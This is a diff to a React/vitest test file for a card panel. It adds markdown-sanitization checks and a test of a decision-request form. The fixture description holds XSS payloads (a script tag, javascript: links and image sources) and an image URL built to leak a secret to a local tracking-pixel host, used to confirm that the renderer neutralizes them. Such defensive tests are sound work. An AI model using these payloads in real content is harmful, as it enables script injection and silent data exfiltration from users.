@@ -1,5 +1,5 @@
 import { QueryClient, QueryClientProvider } from '@tanstack/react-query';
-import { cleanup, render, screen } from '@testing-library/react';
+import { cleanup, fireEvent, render, screen, waitFor } from '@testing-library/react';
 import { afterEach, beforeEach, describe, expect, it, vi } from 'vitest';
 import type { Actor, CardDetail, WhyResponse } from '../api/types';
 import { setStoredToken } from '../shell/browser';
@@ -10,7 +10,8 @@ const approvedDetail: CardDetail = {
   project_id: 1,
   parent_id: null,
   title: 'Approved card',
-  description: '**Ready** <script>alert(1)</script> [bad](javascript:alert(1))',
+  description:
+    '**Ready** <script>alert(1)</script> [bad](javascript:alert(1)) ![suivi](http://127.0.0.1:9999/pixel.png?secret=exfil) ![badimg](javascript:alert(1))',
   status: 'review',
   position: 1024,
   priority: 'medium',
@@ -96,12 +97,16 @@ describe('CardPanel permissions and markdown', () => {
     const validateBtn = await screen.findByRole('button', { name: 'Validate' });
     expect(validateBtn).toBeTruthy();
 
-    // Verify Markdown renders safely without raw <script> tag or javascript: link.
+    // Verify Markdown renders safely without raw <script> tag, javascript: link, or <img> tag.
     expect(document.querySelector('script')).toBeNull();
+    expect(document.querySelector('img')).toBeNull();
     const strong = screen.getByText('Ready');
     expect(strong.tagName.toLowerCase()).toBe('strong');
     const badLink = screen.getByText('bad') as HTMLAnchorElement;
     expect(badLink.getAttribute('href') ?? '').toBe('');
+    const imgAsLink = screen.getByText('suivi') as HTMLAnchorElement;
+    expect(imgAsLink.tagName.toLowerCase()).toBe('a');
+    expect(imgAsLink.getAttribute('href')).toBe('http://127.0.0.1:9999/pixel.png?secret=exfil');
 
     cleanup();
 
@@ -117,5 +122,61 @@ describe('CardPanel permissions and markdown', () => {
     renderPanel(agentActor);
     await screen.findByRole('heading', { name: 'Approved card' });
     expect(screen.queryByRole('button', { name: 'Validate' })).toBeNull();
+  });
+
+  it('t02b_ask_request_decision_collects_options', async () => {
+    const fetchMock = vi.fn(async (input: RequestInfo | URL, init?: RequestInit) => {
+      const url = String(input);
+      if (url.endsWith('/api/cards/10')) {
+        return new Response(JSON.stringify(approvedDetail), { status: 200 });
+      }
+      if (url.endsWith('/api/cards/10/why')) {
+        return new Response(JSON.stringify(whyResponse), { status: 200 });
+      }
+      if (url.endsWith('/api/cards/10/requests') && init?.method === 'POST') {
+        return new Response(
+          JSON.stringify({
+            id: 50,
+            card_id: 10,
+            run_id: null,
+            kind: 'decision',
+            text: 'Pick one',
+            options: ['Opt A', 'Opt B'],
+            asked_by: 'user',
+            asked_at: 1_700_000_000_000,
+            answered_by: null,
+            answered_at: null,
+            answer: null,
+            withdrawn_at: null,
+          }),
+          { status: 201 },
+        );
+      }
+      return new Response(JSON.stringify([]), { status: 200 });
+    });
+    vi.stubGlobal('fetch', fetchMock);
+
+    renderPanel({ type: 'human' });
+    fireEvent.click(await screen.findByRole('button', { name: 'Ask request' }));
+    fireEvent.change(screen.getByPlaceholderText('What do you need from the user?'), {
+      target: { value: 'Pick one' },
+    });
+    fireEvent.change(screen.getByPlaceholderText('Option 1'), {
+      target: { value: 'Opt A' },
+    });
+    fireEvent.change(screen.getByPlaceholderText('Option 2'), {
+      target: { value: 'Opt B' },
+    });
+    fireEvent.click(screen.getByRole('button', { name: 'Send request' }));
+
+    await waitFor(() => {
+      const post = fetchMock.mock.calls.find(
+        ([u, i]) => String(u).endsWith('/api/cards/10/requests') && i?.method === 'POST',
+      );
+      expect(post).toBeTruthy();
+      const body = JSON.parse(String(post?.[1]?.body));
+      expect(body.kind).toBe('decision');
+      expect(body.options).toEqual(['Opt A', 'Opt B']);
+    });
   });
 });
